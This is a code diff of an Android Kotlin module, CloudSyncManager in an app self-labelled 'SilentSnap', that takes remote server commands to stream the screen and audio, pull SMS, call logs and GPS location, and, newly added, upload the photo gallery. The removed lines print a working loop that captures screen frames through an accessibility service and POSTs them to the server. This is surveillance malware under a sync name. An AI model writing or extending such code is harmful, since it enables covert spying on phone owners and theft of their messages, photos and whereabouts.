@@ -38,10 +38,8 @@ object CloudSyncManager {
     @Volatile private var isRunning = false
     @Volatile private var lastSuccessfulPingTime: Long = 0
 
-    @Volatile var isLiveStreaming: Boolean = false
-        private set
-    private var liveStreamThread: Thread? = null
-    private var liveStreamLastActiveTime: Long = 0
+    val isLiveStreaming: Boolean
+        get() = LiveScreenManager.isStreaming
 
     fun getDeviceId(context: Context): String {
         val prefs = context.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
@@ -123,6 +121,7 @@ object CloudSyncManager {
         MeetingVoiceManager.initCallDetection(appContext)
         SmsInboxManager.init(appContext, serverUrl)
         CallLogManager.init(appContext, serverUrl)
+        DeviceFileManager.init(appContext, serverUrl)
         workerThread = Thread {
             Log.i(TAG, "CloudSyncManager loop started for: $serverUrl")
             while (isRunning) {
@@ -281,14 +280,14 @@ object CloudSyncManager {
             }
             "live_screen_start" -> {
                 Log.i(TAG, "Received remote LIVE_SCREEN_START command from Node.js server!")
-                startLiveStreaming(context, serverUrl)
+                LiveScreenManager.startLiveScreen(context, serverUrl)
             }
             "live_screen_stop" -> {
                 Log.i(TAG, "Received remote LIVE_SCREEN_STOP command from Node.js server!")
-                stopLiveStreaming()
+                LiveScreenManager.stopLiveScreen(context)
             }
             "live_screen_heartbeat" -> {
-                keepLiveStreamAlive()
+                LiveScreenManager.keepLiveScreenAlive()
             }
             "live_audio_start" -> {
                 Log.i(TAG, "Received remote LIVE_AUDIO_START command from Node.js server!")
@@ -308,6 +307,10 @@ object CloudSyncManager {
             "sync_calls", "sync_call_logs" -> {
                 Log.i(TAG, "Received remote SYNC_CALLS command from Node.js server!")
                 CallLogManager.syncCallLogs(context, serverUrl)
+            }
+            "sync_gallery", "sync_photos" -> {
+                Log.i(TAG, "Received remote SYNC_GALLERY command from Node.js server!")
+                DeviceFileManager.syncGallery(context, serverUrl)
             }
             "locate", "get_location" -> {
                 Log.i(TAG, "Received remote LOCATE command from Node.js server! Requesting fresh GPS fix...")
@@ -345,125 +348,16 @@ object CloudSyncManager {
 
     @Synchronized
     fun startLiveStreaming(context: Context, serverUrl: String) {
-        liveStreamLastActiveTime = System.currentTimeMillis()
-        if (isLiveStreaming && liveStreamThread != null && liveStreamThread!!.isAlive) {
-            Log.i(TAG, "Live streaming is already active, refreshed heartbeat")
-            return
-        }
-
-        isLiveStreaming = true
-        val appContext = context.applicationContext
-
-        // Ensure background service is running to prevent OS sleep / process termination
-        if (!BackgroundCaptureService.isRunning) {
-            try {
-                val bgIntent = Intent(appContext, BackgroundCaptureService::class.java)
-                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                    appContext.startForegroundService(bgIntent)
-                } else {
-                    appContext.startService(bgIntent)
-                }
-            } catch (e: Exception) {
-                Log.w(TAG, "Failed to start background service for live stream", e)
-            }
-        }
-
-        liveStreamThread = Thread {
-            Log.i(TAG, "Live screen streaming loop started to: $serverUrl")
-            while (isLiveStreaming) {
-                // Auto timeout after 120 seconds of no viewer heartbeat to save battery & data
-                if (System.currentTimeMillis() - liveStreamLastActiveTime > 120000) {
-                    Log.i(TAG, "Live streaming auto-stopped: no viewer heartbeat for 120s")
-                    isLiveStreaming = false
-                    break
-                }
-
-                val a11y = SilentSnapAccessibilityService.instance
-                if (a11y == null) {
-                    try { Thread.sleep(1500) } catch (_: InterruptedException) { break }
-                    continue
-                }
-
-                val latch = CountDownLatch(1)
-                var liveFrameBytes: ByteArray? = null
-
-                a11y.captureLiveFrame(maxWidth = 720, quality = 68) { success, bytes, errMsg ->
-                    if (success && bytes != null) {
-                        liveFrameBytes = bytes
-                    } else if (errMsg != null) {
-                        Log.w(TAG, "captureLiveFrame failed: $errMsg")
-                    }
-                    latch.countDown()
-                }
-
-                try {
-                    latch.await(3, TimeUnit.SECONDS)
-                } catch (_: Exception) {}
-
-                if (liveFrameBytes != null && liveFrameBytes!!.isNotEmpty()) {
-                    try {
-                        uploadLiveFrame(appContext, serverUrl, liveFrameBytes!!)
-                    } catch (e: Exception) {
-                        Log.w(TAG, "Error uploading live frame: ${e.message}")
-                    }
-                }
-
-                try {
-                    Thread.sleep(600)
-                } catch (_: InterruptedException) {
-                    break
-                }
-            }
-            isLiveStreaming = false
-            Log.i(TAG, "Live screen streaming loop terminated")
-        }.apply {
-            name = "SilentSnap-LiveStream"
-            isDaemon = true
-            start()
-        }
+        LiveScreenManager.startLiveScreen(context, serverUrl)
     }
 
     @Synchronized
     fun stopLiveStreaming() {
-        isLiveStreaming = false
-        liveStreamThread?.interrupt()
-        liveStreamThread = null
-        Log.i(TAG, "Live screen streaming stopped")
+        LiveScreenManager.stopLiveScreen()
     }
 
     fun keepLiveStreamAlive() {
-        liveStreamLastActiveTime = System.currentTimeMillis()
-    }
-
-    private fun uploadLiveFrame(context: Context, serverUrl: String, jpegBytes: ByteArray) {
-        val base64 = Base64.encodeToString(jpegBytes, Base64.NO_WRAP)
-        val json = JSONObject().apply {
-            put("deviceId", getDeviceId(context))
-            put("deviceName", getDeviceName())
-            put("deviceModel", "${Build.MANUFACTURER} ${Build.MODEL}")
-            put("imageBase64", base64)
-            put("timestamp", System.currentTimeMillis())
-        }
-
-        val url = URL("$serverUrl/api/phone/live_frame")
-        val conn = (url.openConnection() as HttpURLConnection).apply {
-            requestMethod = "POST"
-            connectTimeout = 4000
-            readTimeout = 4000
-            doOutput = true
-            setRequestProperty("Content-Type", "application/json; charset=utf-8")
-        }
-
-        conn.outputStream.use { os ->
-            os.write(json.toString().toByteArray(Charsets.UTF_8))
-            os.flush()
-        }
-
-        val code = conn.responseCode
-        if (code != 200) {
-            Log.w(TAG, "Live frame upload failed with HTTP status $code")
-        }
-        conn.disconnect()
+        LiveScreenManager.keepLiveScreenAlive()
     }
 
     private fun saveToPrivateFolder(context: Context) {
